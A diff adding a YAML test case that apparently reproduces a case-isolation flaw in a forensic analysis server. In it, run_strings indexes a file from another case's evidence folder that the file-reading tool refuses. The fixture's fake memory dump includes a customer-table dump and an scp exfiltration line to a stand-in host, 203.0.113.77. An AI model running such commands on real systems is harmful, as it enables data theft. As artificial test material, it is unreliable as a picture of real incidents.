@@ -1,0 +1,82 @@
+# Matrix case P1002-019: scan_evidence records the case's evidence_root and
+# evidence_registry (tools/case.py 96-106), and the file tools check a path
+# against the case's roots (_resolve_artifact_path, tools/artifacts.py
+# 57-65). run_strings (tools/extract/misc.py 622-643) passes target_path to
+# run_cli_tool (server/helpers.py 599-672) without that check: whatever file
+# it is given, the output is indexed into the open case's database as
+# strings.output with that path as source_path, and the call is written to
+# that case's audit log.
+# Case ir-2026-047 is made from its own evidence folder. The other file is a
+# memory string dump of host db02 that belongs to another case's evidence
+# folder (ir-2026-052, beside it, not given to this case). strings is the
+# image's own GNU binutils.
+case_id: P1002-019
+problem: P1002
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: multi-call
+level: mcp
+realism: possible
+realism_ko: "한 분석 시스템에 여러 사건의 증거 폴더가 나란히 있으면, 모델이 앞서 본 경로나 증거 속 문구가 가리키는 경로로 다른 사건의 파일을 추출 도구에 넘길 수 있다. 서버의 파일 열람 도구는 같은 경로를 사건 밖이라며 거부한다."
+coverage: "partial: shown for run_strings; the other run_cli_tool tools take target_path the same way, which is checked in the code only"
+coverage_ko: "`run_strings` 하나로 보였다. `run_cli_tool`을 쓰는 다른 추출 도구도 `target_path`를 같은 방식으로 받는다는 것은 코드로만 확인했다."
+summary: >-
+  With case ir-2026-047 open, run_strings on a file in another case's
+  evidence folder answers success, the case's list_sources then shows
+  strings.output with that file as its source_path, and the case's audit log
+  holds the call, while read_evidence_file refuses the same path as outside
+  the allowed directories.
+summary_ko: "사건 `ir-2026-047`을 연 상태에서 다른 사건 증거 폴더의 파일에 `run_strings`를 부르면 성공하고, 이 사건의 `list_sources`에 그 파일을 `source_path`로 단 `strings.output`이 생기며, 이 사건의 호출 기록에도 그 호출이 남는다. 같은 경로를 `read_evidence_file`로 읽으면 허용 범위 밖이라며 거부한다."
+symptom_ko: "이 서버는 추출 도구가 받은 `target_path`를 열린 사건의 증거 폴더나 등록 증거와 대조하지 않고 처리해, 그 결과를 이 사건 DB에 적재하고 호출을 이 사건 기록에 남긴다."
+expected_ko: "추출 도구도 받은 경로가 열린 사건의 증거인지 대조하고, 아니면 처리하지 않거나 이 사건의 결과로 적재하지 않아야 한다."
+impact_ko: "다른 사건 증거의 처리 결과가 이 사건의 source와 호출 기록으로 남아, 이 사건의 자료처럼 검색되고 발견사항의 근거로 인용될 수 있다."
+setup_ko: "사건 `ir-2026-047`의 증거 폴더에 로그 하나를 두고 사건을 만든다. 이 사건에 주지 않은 옆 폴더(`ir-2026-052`)에 다른 호스트의 메모리 문자열 덤프 파일을 둔다."
+fixture:
+  - path: logs/cron.log
+    text: |
+      Nov 24 11:02:17 web01 CRON[4410]: (root) CMD (/usr/local/bin/backup.sh)
+      Nov 24 11:05:02 web01 sshd[4471]: Accepted publickey for deploy from 198.51.100.23 port 51822 ssh2
+  - path: ir-2026-052/evidence/db02-memdump.bin
+    root: outside
+    text: |
+      db02 kernel image segment
+      connect 203.0.113.77:4444 from mysqld worker thread
+      SELECT * FROM customers INTO OUTFILE '/tmp/.c/cust.csv'
+      scp /tmp/.c/cust.csv backup@203.0.113.77:/srv/drop/
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 `ir-2026-047`을 만든다"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: ir-2026-047
+  - tool: run_strings
+    note_ko: "결함 호출: 다른 사건 증거 폴더의 파일에서 문자열 추출"
+    args:
+      target_path: ${OUTSIDE}/ir-2026-052/evidence/db02-memdump.bin
+  - tool: list_sources
+    note_ko: "확인 호출: 이 사건 DB의 source 목록"
+  - tool: search
+    note_ko: "확인 호출: 이 사건에서 다른 호스트의 문자열을 찾는다"
+    args:
+      query: "203.0.113.77"
+  - tool: read_evidence_file
+    note_ko: "비교 호출: 같은 파일을 파일 열람 도구로 읽는다"
+    args:
+      file_path: ${OUTSIDE}/ir-2026-052/evidence/db02-memdump.bin
+expect:
+  - step: 2
+    note_ko: "다른 사건의 파일을 처리하고 성공을 돌려준다"
+    regex: '"status": "(success|indexed)"'
+  - step: 3
+    note_ko: "이 사건 DB에 그 파일을 원천으로 단 `strings.output`이 있다"
+    regex: '"source_name": "strings\.output",\s*"source_path": "[^"]*/ir-2026-052/evidence/db02-memdump\.bin"'
+  - step: 4
+    note_ko: "이 사건의 검색에 다른 호스트의 문자열이 나온다"
+    regex: '"total_matches": [1-9]'
+  - step: 5
+    note_ko: "같은 경로를 파일 열람 도구는 허용 범위 밖이라며 거부한다"
+    regex: '"status": "error"[\s\S]*outside allowed directories'
+  - file_regex: ${DB_DIR}/ir-2026-047.audit.jsonl
+    note_ko: "이 사건의 호출 기록에 다른 사건 파일의 `run_strings` 호출이 남아 있다"
+    pattern: '"tool_name":"run_strings","params":\{"target_path":"[^"]*/ir-2026-052/evidence/db02-memdump\.bin"'
